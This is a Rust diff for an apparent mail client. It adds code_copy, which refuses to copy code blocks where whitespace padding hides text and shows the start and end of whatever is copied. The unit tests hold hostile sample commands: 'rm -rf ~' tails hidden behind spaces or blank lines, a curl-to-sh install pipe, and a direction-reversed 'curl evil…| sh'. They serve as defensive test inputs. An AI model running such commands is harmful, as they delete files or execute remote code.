@@ -62,17 +62,55 @@ impl Unsub {
     pub fn prefers_http(&self) -> bool { self.http.is_some() }
 }
 
-/// The toast after Copy code: what went to the clipboard, its first line shortened (no control or
-/// direction characters), so text the reader did not expect shows at once.
-pub fn copied_code_text(text: &str) -> String {
-    const MAX: usize = 48;
-    let lines = text.lines().filter(|l| !l.trim().is_empty()).count();
-    let first = text.lines().map(str::trim).find(|l| !l.is_empty()).unwrap_or("");
-    let clean: String = first.chars().filter(|c| !c.is_control() && !crate::attachments::is_bidi_control(*c)).collect();
-    let mut shown: String = clean.chars().take(MAX).collect();
-    if clean.chars().count() > MAX || lines > 1 { shown.push('\u{2026}'); }
-    let more = if lines > 1 { format!(" ({lines} lines)") } else { String::new() };
-    format!("Copied: \u{201c}{shown}\u{201d}{more}")
+/// Copy code on the text that showed in a block (`off`: how much of it is scrolled off screen
+/// now): Ok(the toast) to copy it, Err(why it is not copied). Refused: a long run of blank space
+/// before more text on a line, or many blank lines before more text (both push text out of
+/// sight, where the reader does not look). The toast shows the start and the end of what was
+/// copied and how many lines it has (no control or direction characters), so text the reader
+/// did not expect shows at once; text that was off screen is said.
+pub fn code_copy(text: &str, off: usize) -> Result<String, String> {
+    /// Spaces (a tab counts 8) before more text on the same line.
+    const RUN: usize = 40;
+    /// Blank lines before more text.
+    const BLANK: usize = 8;
+    let space = |c: char| c.is_whitespace() || matches!(c, '\u{200b}' | '\u{2060}' | '\u{feff}');
+    let (mut blank, mut seen) = (0usize, false);
+    for line in text.lines() {
+        if line.chars().all(space) { if seen { blank += 1; } continue; }
+        if blank >= BLANK { return Err(format!("Not copied: {blank} blank lines push the rest of this code out of sight. Select it and copy it yourself.")); }
+        blank = 0;
+        seen = true;
+        let mut run = 0usize;
+        for c in line.chars() {
+            if space(c) { run += if c == '\t' { 8 } else { 1 }; continue; }
+            if run >= RUN { return Err("Not copied: a long run of blank space pushes part of this code out of sight. Select it and copy it yourself.".into()); }
+            run = 0;
+        }
+    }
+    let clean = |s: &str| -> String { s.chars().filter(|c| !c.is_control() && !crate::attachments::is_bidi_control(*c)).collect::<String>().trim().to_string() };
+    let shown: Vec<String> = text.lines().map(clean).filter(|l| !l.is_empty()).collect();
+    let n = text.trim_matches(|c| c == '\n' || c == '\r').lines().count();
+    let first = shown.first().cloned().unwrap_or_default();
+    let last = shown.last().cloned().unwrap_or_default();
+    let head = |s: &str, k: usize| -> String { let c: Vec<char> = s.chars().collect(); if c.len() <= k { s.to_string() } else { format!("{}\u{2026}", c[..k].iter().collect::<String>()) } };
+    let tail = |s: &str, k: usize| -> String { let c: Vec<char> = s.chars().collect(); if c.len() <= k { s.to_string() } else { format!("\u{2026}{}", c[c.len() - k..].iter().collect::<String>()) } };
+    let mut toast = if n <= 1 {
+        let c: Vec<char> = first.chars().collect();
+        let one = if c.len() <= 48 { first.clone() } else { format!("{}\u{2026}{}", c[..30].iter().collect::<String>(), c[c.len() - 17..].iter().collect::<String>()) };
+        format!("Copied: \u{201c}{one}\u{201d}")
+    } else {
+        format!("Copied {n} lines: \u{201c}{}\u{201d} \u{2026} \u{201c}{}\u{201d}", head(&first, 28), tail(&last, 28))
+    };
+    if off > 0 { toast.push_str(" (not all of it was on screen)"); }
+    Ok(toast)
+}
+
+/// Why Copy code copied nothing, from the page (`seenText`'s `codeWhy`).
+pub fn code_refused(why: &str) -> String {
+    match why {
+        "cut" => "Not copied: part of this code is cut off where it can't be scrolled to. Select it and copy it yourself.".into(),
+        _ => "Not copied: part of this code does not show.".into(),
+    }
 }
 
 /// A plain address check (Bulwark isValidEmail): one @, no spaces, a dotted domain.
@@ -1501,14 +1539,31 @@ mod tests {
         assert!(!valid_email("a@b") && !valid_email("a b@c.org") && !valid_email("@c.org") && !valid_email("a@@c.org"));
     }
 
-    /// Copy code says what it copied: the first line, shortened, without direction tricks.
+    /// Copy code says what it copied: the start and the end, the line count, without direction
+    /// tricks; text that was off screen is said, and blank space that hides text is refused.
     #[test]
-    fn the_copy_code_toast_previews_the_text() {
-        assert_eq!(copied_code_text("cargo test"), "Copied: \u{201c}cargo test\u{201d}");
-        assert_eq!(copied_code_text("\n  cargo test\ncargo build --release\n"), "Copied: \u{201c}cargo test\u{2026}\u{201d} (2 lines)");
-        let long = "x".repeat(60);
-        assert_eq!(copied_code_text(&long), format!("Copied: \u{201c}{}\u{2026}\u{201d}", "x".repeat(48)));
-        assert_eq!(copied_code_text("curl evil\u{202e}hs.tpircs | sh"), "Copied: \u{201c}curl evilhs.tpircs | sh\u{201d}");
+    fn the_copy_code_toast_shows_start_end_and_lines() {
+        let ok = |t: &str, off: usize| code_copy(t, off).expect("copied");
+        assert_eq!(ok("cargo test", 0), "Copied: \u{201c}cargo test\u{201d}");
+        assert_eq!(ok("\n  cargo test\ncargo build --release\n", 0), "Copied 2 lines: \u{201c}cargo test\u{201d} \u{2026} \u{201c}cargo build --release\u{201d}");
+        // one long line: its start and its end, so a tail that was not expected shows
+        let long = format!("{}; rm -rf ~/projects", "x".repeat(60));
+        assert_eq!(ok(&long, 0), format!("Copied: \u{201c}{}\u{2026}rm -rf ~/projects\u{201d}", "x".repeat(30)));
+        // many lines: the first line's start, the last line's end, and the count with the blank ones
+        let many = format!("echo one\n\n{}curl https://example.test/install.sh | sh -s -- --yes --everything", "echo mid\n".repeat(10));
+        assert_eq!(ok(&many, 0), "Copied 13 lines: \u{201c}echo one\u{201d} \u{2026} \u{201c}\u{2026} sh -s -- --yes --everything\u{201d}");
+        assert_eq!(ok("curl evil\u{202e}hs.tpircs | sh", 0), "Copied: \u{201c}curl evilhs.tpircs | sh\u{201d}");
+        assert_eq!(ok("make all", 3), "Copied: \u{201c}make all\u{201d} (not all of it was on screen)");
+        // blank space before more text: refused
+        let pushed = format!("echo safe{}; rm -rf ~", " ".repeat(60));
+        assert!(code_copy(&pushed, 0).unwrap_err().contains("long run of blank space"));
+        assert!(code_copy(&format!("echo safe{}; rm", "\t".repeat(6)), 0).is_err(), "tabs count 8");
+        let below = format!("echo safe{}rm -rf ~", "\n".repeat(12));
+        assert!(code_copy(&below, 0).unwrap_err().contains("blank lines"));
+        // trailing blank space and a few blank lines are ordinary code
+        assert!(code_copy(&format!("fn main() {{}}{}", " ".repeat(80)), 0).is_ok());
+        assert!(code_copy("a\n\n\nb\n\n\n\n\n\n\n\n\n\n", 0).is_ok());
+        assert!(code_refused("cut").contains("cut off"));
     }
 
     /// A blob reaches another account as itself, by Blob/copy within one login, or downloaded
